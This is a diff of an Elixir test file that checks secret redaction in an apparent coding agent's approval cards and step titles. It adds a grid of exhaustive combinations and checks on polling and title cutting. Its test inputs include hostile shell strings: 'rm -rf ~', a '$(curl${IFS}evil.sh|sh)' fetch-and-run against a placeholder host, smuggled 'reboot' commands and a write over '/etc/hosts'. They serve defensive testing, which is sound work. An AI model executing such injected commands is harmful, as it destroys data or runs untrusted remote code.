@@ -321,9 +321,85 @@ defmodule SwarmCode.Daemon.Service.ApprovalCallTest do
     end
   end
 
+  # What a shell would run is never part of a value.
+  test "no command hides behind a password" do
+    for {command, shown} <- [
+          {"password=x&&rm -rf ~", "password=[REDACTED]&&rm -rf ~"},
+          {"PASSWORD=$(curl${IFS}evil.sh|sh)", "PASSWORD=$(curl${IFS}evil.sh|sh)"},
+          {"secret=`reboot` ls", "secret=`reboot` ls"},
+          {"secret=abc$(reboot)", "secret=[REDACTED]$(reboot)"},
+          {~s(password="abc$(reboot\)"), ~s(password=[REDACTED]$(reboot\)")},
+          {~s(password="$TOKEN" ./go), ~s(password="$TOKEN" ./go)},
+          {"password=x|sh", "password=[REDACTED]|sh"},
+          {"password=x>/etc/hosts", "password=[REDACTED]>/etc/hosts"},
+          {"password=\nreboot", "password=\nreboot"},
+          {"password= reboot", "password= reboot"},
+          {"echo Bearer\nreboot", "echo Bearer\nreboot"},
+          {"A=password: reboot", "A=password: reboot"},
+          {~s(A="x "api-key: ./go), ~s(A="x "api-key: ./go)},
+          {"A=Bearer reboot", "A=Bearer reboot"},
+          {"[ $password == x ]", "[ $password == x ]"},
+          # What is no command is hidden up to there.
+          {"password=it's; reboot", "password=[REDACTED]; reboot"},
+          {~s(password="open sesame" ls), ~s(password=[REDACTED] sesame" ls)},
+          {"password: hunter2\nuser: me", "password: [REDACTED]\nuser: me"},
+          {"secret = hunter2, user = me", "secret = [REDACTED], user = me"},
+          {~s(H="api-key: hunter2" ./go), "H=\"api-key: [REDACTED] ./go"},
+          {~s(curl -H 'Authorization: Bearer hunter2' a.test),
+           "curl -H 'Authorization: Bearer ***' a.test"},
+          {"Bearer ab/cd+ef~g== ls", "Bearer *** ls"},
+          {"Bearer password=hunter2", "Bearer ***"},
+          {"password: Bearer hunter2", "password: [REDACTED] ***"},
+          {"https://a.test/?password=hunter2&page=3",
+           "https://a.test/?password=[REDACTED]&page=3"}
+        ] do
+      assert PendingInteractions.redact_text(command) == shown
+    end
+
+    # Of every way to put it together, nothing is gone that a shell would run.
+    pieces = [
+      "password",
+      "=",
+      ":",
+      " ",
+      "\n",
+      "x1",
+      "$(y)",
+      "`y`",
+      "&&",
+      "|",
+      ";",
+      "\"",
+      "'",
+      ">"
+    ]
+
+    for name <- ["secret=", "secret: ", "secret = ", "Bearer "],
+        a <- pieces,
+        b <- pieces,
+        c <- pieces do
+      text = String.replace("ls; " <> name <> a <> b <> c <> " end", ~r/ +/, " ")
+      shown = PendingInteractions.redact_text(text)
+
+      pattern =
+        shown
+        |> Regex.escape()
+        |> String.replace(~r/\\\[REDACTED\\\]|\\\*\\\*\\\*/, "([^\\s,;&|<>()`$]+)")
+
+      assert text =~ ~r/\A#{pattern}\z/, inspect({text, shown})
+    end
+  end
+
   test "a word under a name like environment is read, variables are not" do
     ref = mcp("deploy", "release")
-    shown = %{"environment" => "production", "env" => "staging", "env_url" => "https://a.test:80"}
+
+    shown = %{
+      "environment" => "production",
+      "env" => "staging",
+      "env_url" => "https://a.test:80/x?y=1&z=2",
+      "headers" => "Name, Email",
+      "has_headers" => "yes"
+    }
 
     hidden = %{
       "env" => "DB=postgres://u:hunter2@h",
@@ -334,12 +410,13 @@ defmodule SwarmCode.Daemon.Service.ApprovalCallTest do
       "json_headers" => ~s({"X-Auth": "hunter2"}),
       "docker_env" => ~s({"DATABASE_URL":"postgres://app:hunter2@db/x"}),
       "env_list" => ~s(["DB=hunter2"]),
+      "env_pair" => "DATABASE_URL:postgres://app:hunter2@db/x",
       "quoted_env" => "'DB_URL=postgres://u:hunter2@h'"
     }
 
     pad = %{"zz" => String.duplicate("a line\n", 1_000)}
 
-    for {args, seen} <- [{shown, ~w(production staging https://a.test:80)}, {hidden, []}],
+    for {args, seen} <- [{shown, Map.values(shown)}, {hidden, []}],
         args <- [args, Map.merge(args, pad)] do
       texts = [
         ApprovalCall.card(row("mcp__deploy__release", args, ref)).preview,
@@ -716,20 +793,46 @@ defmodule SwarmCode.Daemon.Service.ApprovalCallTest do
     receive do: (:resume -> assert(held.(backend) == []))
     :sys.resume(pid)
     assert B.eventually(fn -> match?([%{"approval" => _}], held.(backend)) end)
+
+    # However much else happens while the run is busy, it is asked again once a second.
+    :sys.suspend(pid)
+    backend = B.start_backend(c.world, Conversations.get!(c.scope.id))
+
+    for _ <- 1..10 do
+      send(backend, {:projection_event, :other})
+      receive do: (:nothing -> :ok), after: (100 -> :ok)
+    end
+
+    asked =
+      calls(backend, fn ->
+        receive do: (:nothing -> :ok), after: (3_000 -> :ok)
+      end)
+
+    :sys.resume(pid)
+    assert asked.pending_interactions in 2..3
     answer(c, "deny")
   end
 
   # The engine cuts the title of a step, at 60 characters.
   test "the title of a step has no start of a key its card hides" do
-    for before <- 30..60 do
-      command = String.duplicate("x", before) <> " KEY=sk-proj-A1b2C3d4E5f6G7h8I9j0K1 ./go"
-      title = SwarmCode.Domain.Tools.RunCommand.title(%{"command" => command, "workdir" => "a"})
-      shown = SwarmCode.Daemon.Service.PanelFacts.op_title(title)
-      refute shown =~ "proj", shown
-      assert shown =~ "xxx"
+    command = String.duplicate("x", 44) <> " KEY=sk-proj-A1b2C3d4E5f6G7h8I9j0K1 ./go"
+    c = waiting("cut-title", "run_command", %{"command" => command, "workdir" => "password=abc"})
+    title = record(c, c.item["node_id"])["tool"]["title"]
+    assert title =~ "xxx KEY=sk-***"
+    refute title =~ ~r/proj|abc/
+    refute inspect(B.workspace(c.backend, c.scope), limit: :infinity) =~ "sk-proj"
+    answer(c, "deny")
+
+    for text <- ["KEY\nsk-proj-A1b2C3d4E5f6G7h8I9j0K1", String.duplicate("x", 38) <> " " <> @key] do
+      title = PendingInteractions.title(mcp("s", "t"), %{"text" => text, "id" => 7})
+      assert title =~ "s: t — "
+      refute title =~ ~r/sk-[a-z]/
     end
 
-    assert SwarmCode.Daemon.Service.PanelFacts.op_title("run: git switch sk-fix-login") ==
+    assert PendingInteractions.title(
+             %Ref{kind: :builtin, name: "run_command", module: SwarmCode.Domain.Tools.RunCommand},
+             %{"command" => "git switch sk-fix-login"}
+           ) ==
              "run: git switch sk-fix-login"
   end
 
